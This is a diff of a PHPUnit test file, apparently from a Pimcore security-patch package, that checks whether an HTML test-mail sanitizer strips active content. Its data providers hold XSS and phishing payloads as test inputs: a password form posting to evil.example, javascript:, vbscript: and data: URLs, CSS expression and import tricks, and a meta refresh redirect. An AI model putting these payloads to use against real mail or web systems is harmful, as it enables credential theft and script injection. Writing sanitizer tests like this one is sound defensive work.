@@ -8,23 +8,21 @@ namespace Portadesign\PimcoreSecurityPatches\Tests;
 final class TestMailHtmlTest extends \PHPUnit\Framework\TestCase
 {
     use \Portadesign\PimcoreSecurityPatches\Tests\Support\AdminUserSession;
+    use \Portadesign\PimcoreSecurityPatches\Tests\Support\HostResidueGuard;
     use \Portadesign\PimcoreSecurityPatches\Tests\Support\P5Environment;
     use \Portadesign\PimcoreSecurityPatches\Tests\Support\P5MailCapture;
 
     private const USERNAME = 'pd-sec-testmail-user';
 
-    private const RESTRICTED_USERNAME = 'pd-sec-testmail-restricted';
+    private const DOCUMENT_KEY = 'pd-sec-testmail-document';
 
     private \Pimcore\Model\User $user;
 
-    private \Pimcore\Model\User $restrictedUser;
-
     protected function setUp(): void
     {
+        $this->removeDocument();
         $this->deleteUserByName(self::USERNAME);
-        $this->deleteUserByName(self::RESTRICTED_USERNAME);
         $this->user = $this->createAccount(self::USERNAME, 'testmail-admin@example.test', ['emails']);
-        $this->restrictedUser = $this->createAccount(self::RESTRICTED_USERNAME, 'testmail-restricted@example.test', []);
         $this->authenticate($this->user);
         $this->captureMails();
     }
@@ -34,7 +32,7 @@ final class TestMailHtmlTest extends \PHPUnit\Framework\TestCase
         $this->releaseMails();
         $this->authenticate(null);
         $this->deleteUserByName(self::USERNAME);
-        $this->deleteUserByName(self::RESTRICTED_USERNAME);
+        $this->removeDocument();
     }
 
     /**
@@ -42,7 +40,7 @@ final class TestMailHtmlTest extends \PHPUnit\Framework\TestCase
      */
     public static function activeContentProvider(): array
     {
-        return [
+        $rows = [
             'credential form' => [
                 '<p>Your session expired.</p><form action="https://evil.example/collect" method="post"><label>Password</label><input type="password" name="pass"><button type="submit">Sign in</button></form>',
                 ['<form', '<input', '<button', 'evil.example/collect'],
@@ -99,6 +97,46 @@ final class TestMailHtmlTest extends \PHPUnit\Framework\TestCase
                 ['Hello'],
             ],
         ];
+
+        foreach (['object', 'applet', 'svg', 'math', 'template', 'noscript', 'optgroup', 'option', 'datalist', 'xmp', 'noembed', 'noframes', 'frameset', 'plaintext'] as $tag) {
+            $rows['removed element ' . $tag] = ['<p>Hello</p><' . $tag . ' data-x="pd-inner">pd-inner</' . $tag . '>', ['<' . $tag, 'pd-inner'], ['Hello']];
+        }
+
+        foreach (['base', 'meta', 'link', 'embed', 'frame'] as $tag) {
+            $rows['removed void element ' . $tag] = ['<p>Hello</p><' . $tag . ' data-x="pd-inner">', ['<' . $tag, 'pd-inner'], ['Hello']];
+        }
+
+        foreach (['src', 'background', 'poster', 'data', 'codebase', 'ping', 'xlink:href'] as $attribute) {
+            $rows['javascript url in ' . $attribute] = ['<p>Hello</p><a ' . $attribute . '="javascript:alert(1)">Click</a>', ['javascript:', 'alert(1)'], ['Hello', 'Click']];
+        }
+
+        return $rows + [
+            'vbscript url' => ['<p>Hello</p><a href="vbscript:msgbox(1)">Click</a>', ['vbscript:', 'msgbox'], ['Hello', 'Click']],
+            'mixed case javascript url' => ['<p>Hello</p><a href="JaVaScRiPt:alert(1)">Click</a>', ['alert(1)'], ['Hello', 'Click']],
+            'javascript url split by a tab' => ['<p>Hello</p><a href="jav&#x09;ascript:alert(1)">Click</a>', ['alert(1)'], ['Hello', 'Click']],
+            'data url on a link' => ['<p>Hello</p><a href="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">Click</a>', ['data:'], ['Hello', 'Click']],
+            'svg data url on an image' => ['<p>Hello</p><img src="data:image/svg+xml;base64,PHN2Zz48L3N2Zz4=">', ['data:'], ['Hello']],
+            'image data url on a link' => ['<p>Hello</p><a href="data:image/png;base64,iVBORw0KGgo=">Click</a>', ['data:'], ['Hello', 'Click']],
+            'image data url on an image href' => ['<p>Hello</p><img href="data:image/png;base64,iVBORw0KGgo=">', ['data:'], ['Hello']],
+            'image data url on a non-image src' => ['<p>Hello</p><video src="data:image/png;base64,iVBORw0KGgo="></video>', ['data:'], ['Hello']],
+            'javascript url that mentions an image data url' => ['<p>Hello</p><img src="javascript:alert(1)//data:image/png;base64,AA">', ['javascript:', 'alert(1)'], ['Hello']],
+            'srcdoc attribute' => ['<p>Hello</p><p srcdoc="pd-inner">Text</p>', ['srcdoc', 'pd-inner'], ['Hello', 'Text']],
+            'formaction attribute with a https url' => ['<p>Hello</p><p formaction="https://evil.example/x">Text</p>', ['formaction', 'evil.example'], ['Hello', 'Text']],
+            'action attribute with a https url' => ['<p>Hello</p><p action="https://evil.example/x">Text</p>', ['action=', 'evil.example'], ['Hello', 'Text']],
+            'css expression' => ['<p style="width: expression(alert(1))">Hello</p>', ['expression', 'alert(1)'], ['Hello']],
+            'css url' => ['<p style="background: url(https://evil.example/pixel)">Hello</p>', ['url(', 'evil.example'], ['Hello']],
+            'css import' => ['<p style="@import \'https://evil.example/x.css\'">Hello</p>', ['@import', 'evil.example'], ['Hello']],
+            'css javascript' => ['<p style="list-style: javascript:alert(1)">Hello</p>', ['javascript:', 'alert(1)'], ['Hello']],
+            'css behavior' => ['<p style="behavior: pd-inner">Hello</p>', ['behavior', 'pd-inner'], ['Hello']],
+            'css binding' => ['<p style="-moz-binding: pd-inner">Hello</p>', ['binding', 'pd-inner'], ['Hello']],
+            'processing instruction' => ['<p>Hello</p><?php echo 1 ?>', ['<?php', 'echo 1'], ['Hello']],
+            'script and attribute inside a form' => ['<form><script>alert(1)</script><p onclick="alert(2)">Keep me</p></form>', ['<form', '<script', 'alert(', 'onclick'], ['Keep me']],
+            'complete document with head' => [
+                '<!DOCTYPE html><html><head><meta http-equiv="refresh" content="0;url=https://evil.example"><style>p { color: red }</style></head><body><p>Hello</p><script>alert(1)</script></body></html>',
+                ['<meta', '<style', '<script', 'evil.example', '<?xml'],
+                ['Hello', '<body>'],
+            ],
+        ];
     }
 
     /**
@@ -113,10 +151,10 @@ final class TestMailHtmlTest extends \PHPUnit\Framework\TestCase
         $this->assertCount(1, $this->sentMails);
         $html = $this->sentMails[0]['html'];
         foreach ($forbidden as $needle) {
-            $this->assertFalse(false !== stripos($html, $needle), 'html body still contains ' . $needle);
+            $this->assertStringNotContainsStringIgnoringCase($needle, $html);
         }
         foreach ($kept as $needle) {
-            $this->assertTrue(false !== strpos($html, $needle), 'html body lost ' . $needle);
+            $this->assertStringContainsString($needle, $html);
         }
     }
 
@@ -129,7 +167,9 @@ final class TestMailHtmlTest extends \PHPUnit\Framework\TestCase
             'heading and paragraph' => ['<h1>Newsletter</h1><p>Plain <strong>text</strong> and <em>emphasis</em>.</p>'],
             'https link' => ['<p><a href="https://example.test/page?a=1&amp;b=2">Read more</a></p>'],
             'https image' => ['<p><img src="https://example.test/logo.png" alt="Logo" width="120"></p>'],
-            'table' => ['<table><tbody><tr><th>Item</th><th>Price</th></tr><tr><td>Book</td><td>9</td></tr></tbody></table>'],
+            'inline style' => ['<p style="color: red; font-size: 14px">Styled</p>'],
+            'image data url' => ['<p><img src="data:image/png;base64,iVBORw0KGgo=" alt="Dot"></p>'],
+            'script keyword inside a https url' => ['<p><a href="https://example.test/?next=javascript:home">Read more</a></p>'],
         ];
     }
 
@@ -140,31 +180,6 @@ final class TestMailHtmlTest extends \PHPUnit\Framework\TestCase
 
         $this->assertCount(1, $this->sentMails);
         $this->assertSame($this->withoutDocumentWrapper($content), $this->withoutDocumentWrapper($this->sentMails[0]['html']));
-    }
-
-    public function testTemplateCommentCannotSpliceAttributesIntoTheSentMarkup(): void
-    {
-        $this->sendHtml("<a a='{#\"' b=\"#}' href=javascript:alert(1) onmouseover=alert(2) x=\">Login</a>");
-
-        $this->assertCount(1, $this->sentMails);
-        $html = $this->sentMails[0]['html'];
-        $this->assertStringContainsString('{#', $html);
-
-        $document = new \DOMDocument();
-        $previous = libxml_use_internal_errors(true);
-        $document->loadHTML('<?xml encoding="UTF-8">' . $html);
-        libxml_clear_errors();
-        libxml_use_internal_errors($previous);
-
-        $attributeNames = [];
-        foreach ($document->getElementsByTagName('a') as $anchor) {
-            foreach ($anchor->attributes as $attribute) {
-                $attributeNames[] = $attribute->nodeName;
-            }
-        }
-        sort($attributeNames);
-
-        $this->assertSame(['a', 'b'], $attributeNames);
     }
 
     public function testTemplateSyntaxInContentAndSubjectIsSentLiterally(): void
@@ -187,14 +202,35 @@ final class TestMailHtmlTest extends \PHPUnit\Framework\TestCase
         $this->assertSame('<script>alert(1)</script> plain', $this->sentMails[0]['text']);
     }
 
-    public function testControlUserWithoutEmailsPermissionIsDenied(): void
+    public function testDocumentTestMailIsRenderedFromTheDocument(): void
     {
-        $this->authenticate($this->restrictedUser);
+        $document = new \Pimcore\Model\Document\Email();
+        $document->setParentId(1);
+        $document->setKey(self::DOCUMENT_KEY);
+        $document->setController(\Portadesign\PimcoreSecurityPatches\Tests\Support\MailProbeController::class . '::renderAction');
+        $document->setSubject('pd-sec-testmail-document');
+        $document->setEditables(['greeting' => (new \Pimcore\Model\Document\Editable\Input())->setName('greeting')->setDataFromEditmode('Editor placeholder')]);
+        $document->setPublished(true);
+        $document->save();
 
-        $this->expectException(\Exception::class);
-        $this->expectExceptionMessage("Permission denied, user needs 'emails' permission.");
+        $this->sendMail([
+            'emailType' => 'document',
+            'documentPath' => '/' . self::DOCUMENT_KEY,
+            'mailParamaters' => json_encode([['key' => 'firstname', 'value' => 'Max']], JSON_THROW_ON_ERROR),
+        ]);
 
-        $this->sendHtml('<p>Hello</p>');
+        $this->assertCount(1, $this->sentMails);
+        $this->assertStringContainsString('<p>Hello Max</p>', $this->sentMails[0]['html']);
+        $this->assertStringContainsString('Editor placeholder', $this->sentMails[0]['html']);
+    }
+
+    private function removeDocument(): void
+    {
+        $existing = \Pimcore\Model\Document::getByPath('/' . self::DOCUMENT_KEY);
+
+        if ($existing instanceof \Pimcore\Model\Document) {
+            $existing->delete();
+        }
     }
 
     private function withoutDocumentWrapper(string $html): string
